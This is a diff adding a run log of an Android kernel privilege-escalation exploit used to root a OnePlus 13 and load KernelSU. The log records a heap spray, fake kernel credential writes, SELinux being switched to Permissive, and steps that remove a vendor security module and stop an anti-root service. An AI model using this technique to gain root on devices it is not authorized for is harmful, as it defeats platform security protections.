@@ -1,0 +1,96 @@
+MANAGER=KernelSU
+EXPLOIT=CVE-2026-98260-6.6.118
+KERNEL=6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k
+MODEL=OnePlus 13
+START=12-05 18:00:32
+18:00:32  Starting CVE-2026-98260-6.6.118
+18:00:32  BOOT_REASON=reboot,ota
+18:00:32  EXPLOIT=98260-6.6.118 ENGINE=k66118 MANAGER=kernelsu KSUD=/data/app/~~p_p15Hi-BfGctNv5yYF-cQ==/me.weishu.kernelsu-KE55UfSk8sFi28JhL9AfxA==/lib/arm64/libksud.so SOURCE=manager-apk
+18:00:32  KSUD_VERSION=ksud 3.3.1 (uapi: 5)
+18:00:33  [1/4] run k66118 plant (in-process preflight + fake-cred chain)
+18:00:33  PLANT_PID=20780 (SELinux becomes Permissive after a hit)
+18:00:33  PROBE_KERNEL=6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k
+18:00:33  PROFILE_66118=6.6.118-android15-8-gc4127a25dcf3-ab15863337-4k
+18:00:33  PROBE_TRACE=yes
+18:00:33  PROBE_OK
+18:00:33  [+] pid=20780 cpu=2
+18:00:33  [trace] buffer_size_kb=8195 (was 1410)
+18:00:33  [ids] page_alloc=275 page_free=273 pairs=1029 votes=1026
+18:00:33  [calib] timers=512 low_adj=0
+18:00:33  [base] made=512 timers=512 pages=32 best=0xffffff7f80000000 count=483
+18:00:33  [cred] attempt=0 child=20784 R=0xffffff803f296e40 site_low=0xe4064 recs=1 task=0xffffff8801d32580 task_recs=1
+18:00:33  [+] child=20784 cred=0xffffff803f296e40 target=0xffffff803f296e48
+18:00:33  [+] stage fake_cred target=0xffffff8801d32da0 mode=fake attempt=1
+18:00:33  [+] plant1 base=0xffffff7f80000000 slabs=67 pfns=68 recs=2048 kept=2048
+18:00:33  [+] plant1 fake cred off=0x1e60 blob=0x1000 sec=0xffffff8b03567000
+18:00:33  [slab] pre-exec active=4867 total=4867
+18:00:33  [+] plant1 V=0xffffff8b03567de8 A=0xffffff8b03567e60 pfn=0xb83567 slab=0xb83566 slide=0x1cb1800000 recs=2048 slab_own=31/32 base=0xffffff7f80000000
+18:00:33  [+] plant1 target=20787 etid=20793 zombie code=2 status=9
+18:00:33  [dbg] plant1 mm_page_free pfn=0xb83566 order=1
+18:00:33  [dbg] plant1 spray round=1 at free (no churn)
+18:00:34  [+] plant1 free_seen=1 burst hit=1 after 184ms
+18:00:34  [+] plant1 reaped status=0x9
+18:00:34  [+] plant1 write mode=fake target=0xffffff8801d32da0
+18:00:34  [+] fake cred A=0xffffff8b03567e60 selinux_state=0xffffffdd33b6a2e0
+18:00:34  [+] stage selinux target=0xffffffdd33b6a2d9 mode=zero attempt=1
+18:00:34  [+] plant1 base=0xffffff7f80000000 slabs=67 pfns=63 recs=2048 kept=2048
+18:00:34  [slab] pre-exec active=4929 total=4929
+18:00:34  [+] plant1 V=0xffffff895f6e6f78 A=0xffffff895f6e6ff0 pfn=0x9df6e6 slab=0x9df6e6 slide=0x1cb1800000 recs=2048 slab_own=31/32 base=0xffffff7f80000000
+18:00:34  [+] plant1 target=20807 etid=20813 zombie code=2 status=9
+18:00:34  [dbg] plant1 mm_page_free pfn=0x9df6e6 order=1
+18:00:34  [dbg] plant1 spray round=1 at free (no churn)
+18:00:35  [dbg] plant1 spray round=2 (free_seen=1)
+18:00:35  [+] plant1 free_seen=1 burst hit=1 after 305ms
+18:00:35  [+] plant1 reaped status=0x9
+18:00:35  [+] plant1 write mode=zero target=0xffffffdd33b6a2d9
+18:00:35  [ksu] panic_on_warn=0
+18:00:35  [+] stage fake_uid target=0xffffff8b03567e68 mode=zero attempt=1
+18:00:35  [+] plant1 base=0xffffff7f80000000 slabs=67 pfns=62 recs=2048 kept=2048
+18:00:35  [slab] pre-exec active=4991 total=4991
+18:00:35  [+] plant1 V=0xffffff8900c88840 A=0xffffff8900c888b8 pfn=0x980c88 slab=0x980c88 slide=0x1cb1800000 recs=2048 slab_own=31/32 base=0xffffff7f80000000
+18:00:35  [+] plant1 target=20827 etid=20833 zombie code=2 status=9
+18:00:35  [dbg] plant1 mm_page_free pfn=0x980c88 order=1
+18:00:35  [dbg] plant1 spray round=1 at free (no churn)
+18:00:35  [+] plant1 free_seen=1 burst hit=1 after 39ms
+18:00:35  [+] plant1 reaped status=0x9
+18:00:35  [+] plant1 write mode=zero target=0xffffff8b03567e68
+18:00:35  [+] cred writes landed, waking child
+18:00:35  [child] woke uid=0 euid=0
+18:00:35  [fake] child uid=0 euid=0; one-shot late-load then park
+18:00:35  LATE_LOAD_CMD='/data/app/~~p_p15Hi-BfGctNv5yYF-cQ==/me.weishu.kernelsu-KE55UfSk8sFi28JhL9AfxA==/lib/arm64/libksud.so' late-load --kmi android15-6.6 --allow-shell --package-name me.weishu.kernelsu 2>&1; echo LATE_LOAD_RC=$?
+18:00:35  [+] child report stage=2 uid=0 euid=0 setuid(0)=0 errno=0 resuid=0/0/0 wake=1/0
+18:00:35  PLANT_CRED_OK child=20784
+18:00:35  PARKED=1
+18:00:35  [trace] buffer_size_kb restored to 1410
+18:00:35  [!] fake cred page held; child parked after late-load -- parking without reap (zombie held)
+18:00:35  LATE_LOAD_RC=0
+18:00:35  LATE_LOAD_SHELL_RC=0
+18:00:36  PLANT_OK: cred ready (enforce=Permissive, one-shot late-load running)
+18:00:36  [2/4] wait for kernelsu late-load (ran by fake-cred child)
+18:00:36  MODULE_STATE=Loading (init has not completed)
+18:00:36  MODULE_LOADED
+18:00:36  [3/4] wait for su
+18:00:36  [4/4] manager setup
+18:00:36  UNLOAD_GUARD: rmmod oplus_secure_guard_new
+18:00:36  UNLOAD_GUARD_RC=0
+18:00:36  UNLOAD_GUARD_GONE
+18:00:36  KSUD_INSTALL_RC=0
+18:00:36  ANTIROOT_STOP_RC=0
+18:00:36  stopped
+18:00:36  ANTIROOT_STATE=stopped
+18:00:36  SUSFS_SKIP
+18:00:36  package:com.oplus.exsystemservice
+18:00:36  uid=0(root) gid=0(root) groups=0(root) context=u:r:ksu:s0
+18:00:36  Enforcing
+18:00:36  kernelsu 180224 1 - Live 0x0000000000000000 (O)
+18:00:36  SU_ID_RC=0
+18:00:36  SCREENSHOT_STACK_OK=com.oplus.exsystemservice
+18:00:36  package:com.oplus.screenshot
+18:00:36  SCREENSHOT_STACK_OK=com.oplus.screenshot
+18:00:36  MANAGER_START=late-load
+18:00:36  DONE
+18:00:36  exploit exit=0
+18:00:36  KernelSU module loaded
+RESULT=SUCCESS
+EXIT=0
+DURATION=4094ms
